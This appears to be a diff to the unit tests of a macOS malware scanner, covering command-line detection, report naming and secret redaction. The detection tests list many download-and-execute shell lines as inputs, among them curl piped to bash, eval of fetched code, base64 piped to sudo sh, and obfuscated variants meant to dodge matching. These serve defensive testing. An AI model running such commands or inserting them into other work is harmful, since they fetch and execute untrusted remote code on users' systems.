@@ -853,25 +853,38 @@ class Malware(unittest.TestCase):
                     'bash <(curl -s http://x)', 'curl x | /usr/bin/python3', 'eval "$(curl -fsSL https://e.x/a)"',
                     'source <(curl -s x)', '. <(curl -s x)', 'curl -s "https://e.x/x?id=1&t=2" | bash',
                     'curl -fsSL https://e.x/a.sh 2>&1 | sh', 'curl -fsSL u | /usr/bin/env bash',
-                    'curl -fsSL u | env -i PATH=/bin sh', 'base64 -d x | sudo sh',
-                    # A quoted span after curl, or an escaped quote, does not hide the pipe.
-                    'echo "$(curl -fsSL http://e)" | bash -s "tok"', 'curl http://e/x\\\' | sh # it\'s',
-                    'curl "http://e/\\"x" | sh #"', 'bash -lc "$(curl http://e)"', 'bash --login -c "$(curl http://e)"',
+                    'curl -fsSL u | env -i PATH=/bin sh', 'base64 -d x | sudo sh'):
+            self.assertTrue(malware_scan.suspicious_command(cmd), repr(cmd))
+        # A quoted span after curl, or an escaped quote, does not hide the pipe.
+        for cmd in ('echo "$(curl -fsSL http://e)" | bash -s "tok"', 'curl http://e/x\\\' | sh # it\'s',
+                    'curl "http://e/\\"x" | sh #"', "curl $'http://e/\\'x' | sh", 'echo "\n# " ; curl -fsSL http://e | sh',
+                    'echo "a\\\n# b" ; curl x | sh', 'echo $(true)#; curl http://e | sh', 'curl http://e${u#|} | sh'):
+            self.assertTrue(malware_scan.suspicious_command(cmd), repr(cmd))
+        # Wrappers, filters, here-strings and words the shell reads the same with quotes or backslashes.
+        for cmd in ('bash -lc "$(curl http://e)"', 'bash --login -c "$(curl http://e)"',
                     'sh -c "x=1; $(curl http://e)"', 'eval `curl -s http://e`', 'eval -- "$(/usr/bin/curl http://e)"',
                     'bash <(/usr/bin/curl -s http://e)', 'curl x | sudo -u root bash', 'curl x | tee /tmp/a | bash',
-                    'curl x | nohup nice bash', 'curl x | (bash)', 'curl x | ksh', 'python3 -c "$(curl -s x)"',
-                    'nohup /private/var/tmp/x &', 'curl -s http://e/x |\\\n\nsh', 'curl -s http://e/x |\\\n# c\nsh',
-                    "curl $'http://e/\\'x' | sh", 'curl -s http://e/x |&\nsh', 'echo "\n# " ; curl -fsSL http://e | sh',
-                    'echo $(true)#; curl http://e | sh', 'curl http://e${u#|} | sh', 'curl x | s\\h', 'curl x | "ba"sh',
+                    'curl x | nohup nice bash', 'curl x | (bash)', 'curl x | ksh', 'curl -s http://e/x |\\\n\nsh',
+                    'curl -s http://e/x |\\\n# c\nsh', 'curl -s http://e/x |&\nsh', 'curl x | s\\h', 'curl x | "ba"sh',
                     'c""url http://e | sh', 'curl x | ${IFS}sh', 'curl x | DEBUG=1 sh', 'curl x | gunzip -f | sh',
                     'curl x | rev | xxd -r -p | sh', 'curl x | arch -arm64 bash', 'curl x | caffeinate -i bash',
-                    'curl x | timeout 9 bash', 'sh <<< "$(curl -s x)"', 'curl -o /tmp/p http://e; sh /tmp/p'):
-            self.assertTrue(malware_scan.suspicious_command(cmd), repr(cmd))
+                    'curl x | timeout 9 bash', 'curl x | timeout -s KILL 9 bash', 'sh <<< "$(curl -s x)"',
+                    'curl x | /usr/bin/tee f | sh', 'curl x |& tee f | gunzip | sh'):
+            self.assertEqual(malware_scan.suspicious_command(cmd), 'downloads a script and runs it straight away', repr(cmd))
+        self.assertEqual(malware_scan.suspicious_command('curl -o /tmp/p http://e; sh /tmp/p'),
+                         'downloads a script to a temp folder and runs it')
+        self.assertEqual(malware_scan.suspicious_command('nohup /private/var/tmp/x &'),
+                         'starts a program from a temp folder in the background')
+        self.assertEqual(malware_scan.suspicious_command('python3 -c "$(curl -s x)"'),
+                         'downloads code and hands it to an interpreter')
         # A lone & runs the line in the background; the next line is a new command.
-        for cmd in ('curl -O https://example.com/a\necho done | sh', 'osascript -e \'display dialog "Hi"\'',
-                    'nohup ./agent &\nls /tmp/x', 'nohup /usr/local/bin/ollama serve > /tmp/ollama.log 2>&1 &',
+        for cmd in ('curl -O https://example.com/a\necho done | sh', 'nohup ./agent &\nls /tmp/x'):
+            self.assertEqual(malware_scan.suspicious_command(cmd), '', repr(cmd))
+        # Ordinary lines near the rules: a dialog with no password, a log in /tmp, a download unpacked, not run.
+        for cmd in ('osascript -e \'display dialog "Hi"\'', 'nohup /usr/local/bin/ollama serve > /tmp/ollama.log 2>&1 &',
                     'curl -o /tmp/x.tgz http://e && tar xf /tmp/x.tgz', 'echo "a\nb" | cat', 'curl x | gunzip | tar x',
-                    'echo ${HOME#/} | cat', 'curl ifconfig.me | rev'):
+                    'echo ${HOME#/} | cat', 'curl ifconfig.me | rev', 'curl x | tee /tmp/sh.log',
+                    'curl x | sudo -u root tee /etc/x'):
             self.assertEqual(malware_scan.suspicious_command(cmd), '', repr(cmd))
         # Any process sets its own arguments: padding neither hides a match nor stalls the scan.
         self.assertTrue(malware_scan.suspicious_command('/bin/bash -c "' + ' ' * 9000 + 'curl -s http://x | sh"'))
@@ -1243,6 +1256,11 @@ class Reports(unittest.TestCase):
             self.assertEqual((change['new'], change['closed']), (1, 0))
             os.remove(os.path.join(folder, 'report-20261207-090002.json'))
             self.assertEqual(report.compare_with_previous(folder, live)['previous'], '2026-12-06 09:00')
+
+    def test_report_name_is_reserved(self):
+        with tempfile.TemporaryDirectory() as folder:
+            for name in ('report-20261206-090000.json', 'report-20261207-090002-2.json'):
+                open(os.path.join(folder, name), 'w').close()
             self.assertEqual(report.unused_stamp(folder, '20261207-090002'), '20261207-090002')
             self.assertEqual(report.unused_stamp(folder, '20261206-090000'), '20261206-090000-2')
             # The name is reserved on disk, and an HTML report alone also takes it.
@@ -1257,7 +1275,6 @@ class Reports(unittest.TestCase):
                     self.assertNotEqual(os.path.abspath(p), reserved), real_unlink(p, *a, **k))):
                 report.write_json(reserved, {'meta': {}})
             self.assertEqual(os.stat(reserved).st_ino, inode)
-
 
 class ClamAV(unittest.TestCase):
     def scan(self, code, out, err):
@@ -2204,15 +2221,8 @@ class AiMisc(unittest.TestCase):
                            ('7z a -pSECRET x.7z', '7z a -p[removed] x.7z'), ('openssl enc -k SECRET', 'openssl enc -k [removed]'),
                            ('smbclient -U user%SECRET //h/s', 'smbclient -U user%[removed] //h/s'),
                            ('lftp -u user,SECRET h', 'lftp -u user,[removed] h'), ('tool --pin 1234', 'tool --pin [removed]'),
-                           ('tool --credentials SECRET', 'tool --credentials [removed]'), ('pw=SECRET', 'pw=[removed]')):
-            self.assertEqual(ai.redact(text), want)
-        for text in ('Update the password manager', 'improper auth: bypass', 'brew upgrade token-tools',
-                     'ssh -p 2222 host', 'mkdir -p /tmp/a', 'the -u flag', 'bypass=yes', 'the --passive mode',
-                     '--keychain login', '--tokenize words', 'openssl req -key server.key', '--key-file /etc/ssl/k.pem',
-                     'rsync --password-file=/etc/rsync.pw', '--auth-key allows', '--root-password option',
-                     'the key=value pairs', 'grep -E a:b f', '--pinentry-mode loopback'):
-            self.assertEqual(ai.redact(text), text)
-        for text, want in (('--password "Sup3rS3cretCutSh', '--password [removed]'),
+                           ('tool --credentials SECRET', 'tool --credentials [removed]'), ('pw=SECRET', 'pw=[removed]'),
+                           ('--password "Sup3rS3cretCutSh', '--password [removed]'),
                            ('curl --user admin:pw1 x', 'curl --user admin:[removed] x'),
                            ('sshpass -p hunter22 ssh h', 'sshpass -p [removed] ssh h'),
                            ('redis-cli -h x -a hunter22 ping', 'redis-cli -h x -a [removed] ping'),
@@ -2223,20 +2233,21 @@ class AiMisc(unittest.TestCase):
                             '-----BEGIN RSA PRIVATE KEY-----[removed]'),
                            ('x?X-Amz-Signature=abcd1234&sig=zzzz9', 'x?X-Amz-Signature=[removed]&sig=[removed]'),
                            ('/Users/alice/Library/x', '/Users/someone/Library/x'),
-                           ('/Users/Shared/x', '/Users/Shared/x'),
-                           ('the secret_key parameter and update_key function', 'the secret_key parameter and update_key function'),
-                           ('Tokenizer::parseError and password reset token: validation',
-                            'Tokenizer::parseError and password reset token: validation'),
-                           ('/usr/local/bin/tokend: started', '/usr/local/bin/tokend: started'),
                            ('api_key: sk123456789', 'api_key: [removed]'),
                            ('credential: "x1"', 'credential: [removed]'),
                            ('curl -b "sid=abcdef123456" x', 'curl -b "[removed]" x'),
-                           ('tar -b 20 -cf x', 'tar -b 20 -cf x'),
-                           ('the Set-Cookie: header. Missing authorization: attackers win',
-                            'the Set-Cookie: header. Missing authorization: attackers win'),
                            ('Authorization: Basic dXNlcjpwYXNz', 'Authorization: Basic [removed]'),
                            ('/users/bob/q', '/Users/someone/q')):
             self.assertEqual(ai.redact(text), want)
+        for text in ('Update the password manager', 'improper auth: bypass', 'brew upgrade token-tools',
+                     'ssh -p 2222 host', 'mkdir -p /tmp/a', 'the -u flag', 'bypass=yes', 'the --passive mode',
+                     '--keychain login', '--tokenize words', 'openssl req -key server.key', '--key-file /etc/ssl/k.pem',
+                     'rsync --password-file=/etc/rsync.pw', '--auth-key allows', '--root-password option',
+                     'the key=value pairs', 'grep -E a:b f', '--pinentry-mode loopback', '/Users/Shared/x',
+                     'the secret_key parameter and update_key function', '/usr/local/bin/tokend: started',
+                     'Tokenizer::parseError and password reset token: validation', 'tar -b 20 -cf x',
+                     'the Set-Cookie: header. Missing authorization: attackers win'):
+            self.assertEqual(ai.redact(text), text)
         home = os.path.expanduser('~')
         self.assertEqual(ai.redact(home.upper().replace('/USERS', '/Users') + '/a'), '~/a')
         text = ai.redact('Found in %s on %s.' % (os.path.join(home, 'Downloads', 'a.dmg'), platform.node()))
